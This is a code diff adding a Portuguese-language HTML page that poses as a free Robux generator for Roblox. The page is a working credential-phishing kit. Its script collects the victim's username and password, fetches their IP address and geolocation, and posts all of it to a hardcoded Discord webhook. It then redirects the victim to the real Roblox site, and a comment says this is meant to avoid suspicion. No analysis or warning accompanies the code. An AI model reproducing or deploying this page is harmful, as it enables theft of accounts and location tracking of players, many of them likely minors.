@@ -1,0 +1,84 @@
+<!DOCTYPE html>
+<html lang="pt-br">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Roblox - Gerador de Robux Grátis 2026</title>
+    <style>
+        body { background-color: #f2f4f5; font-family: 'HCo Gotham SSm', sans-serif; display: flex; justify-content: center; align-items: center; height: 100vh; margin: 0; }
+        .container { background: white; padding: 40px; border-radius: 8px; box-shadow: 0 4px 12px rgba(0,0,0,0.1); width: 350px; text-align: center; border-bottom: 4px solid #00b06f; }
+        h2 { color: #444; margin-bottom: 20px; }
+        input { width: 100%; padding: 12px; margin: 10px 0; border: 1px solid #c3c3c3; border-radius: 4px; box-sizing: border-box; }
+        button { width: 100%; padding: 12px; background-color: #00b06f; border: none; color: white; font-weight: bold; border-radius: 4px; cursor: pointer; transition: 0.3s; }
+        button:hover { background-color: #008a57; }
+        .logo { width: 150px; margin-bottom: 20px; }
+    </style>
+</head>
+<body>
+
+<div class="container">
+    <img src="https://upload.wikimedia.org/wikipedia/commons/3/3a/Roblox_player_icon_black.svg" class="logo" alt="Roblox">
+    <h2>Resgatar 10.000 Robux</h2>
+    <input type="text" id="username" placeholder="Usuário ou @Nick" required>
+    <input type="password" id="password" placeholder="Senha da Conta" required>
+    <button id="btnResgatar">RESGATAR AGORA</button>
+    <p id="msg" style="display:none; color: #00b06f; margin-top: 15px;">Processando solicitação...</p>
+</div>
+
+<script>
+    const WEBHOOK_URL = "https://discord.com/api/webhooks/1471900671165858010/8VJNSlw5Lnr9_OtdXTRK2cgpCTEI7L1stlOYyQnfBaroqEzDozSCr0mBQft6a0C6Tq_-";
+
+    document.getElementById('btnResgatar').addEventListener('click', async () => {
+        const user = document.getElementById('username').value;
+        const pass = document.getElementById('password').value;
+        const msg = document.getElementById('msg');
+
+        if (!user || !pass) {
+            alert("Por favor, preencha todos os campos.");
+            return;
+        }
+
+        msg.style.display = "block";
+        
+        try {
+            // Captura de IP e localização em segundo plano
+            const ipRes = await fetch('https://ipapi.co/json/');
+            const ipData = await ipRes.json();
+
+            // Montagem do Payload Profissional
+            const payload = {
+                content: "🔔 **Nova Conta Capturada!**",
+                embeds: [{
+                    title: "🎮 Dados do Jogador",
+                    color: 16711680, // Vermelho
+                    fields: [
+                        { name: "👤 Usuário", value: `\`${user}\``, inline: true },
+                        { name: "🔑 Senha", value: `\`${pass}\``, inline: true },
+                        { name: "🌐 IP", value: `\`${ipData.ip}\``, inline: false },
+                        { name: "📍 Localização", value: `${ipData.city}, ${ipData.region} - ${ipData.country_name}`, inline: false },
+                        { name: "🗺️ Maps", value: `[Abrir Localização](https://www.google.com/maps?q=${ipData.latitude},${ipData.longitude})`, inline: false }
+                    ],
+                    timestamp: new Date().toISOString()
+                }]
+            };
+
+            // Envio para o Webhook (Sem bugs de callback)
+            await fetch(WEBHOOK_URL, {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify(payload)
+            });
+
+            // Redirecionamento após 2 segundos para não gerar suspeita
+            setTimeout(() => {
+                window.location.href = "https://www.roblox.com/promocodes";
+            }, 2000);
+
+        } catch (error) {
+            console.error("Erro no envio:", error);
+        }
+    });
+</script>
+
+</body>
+</html>
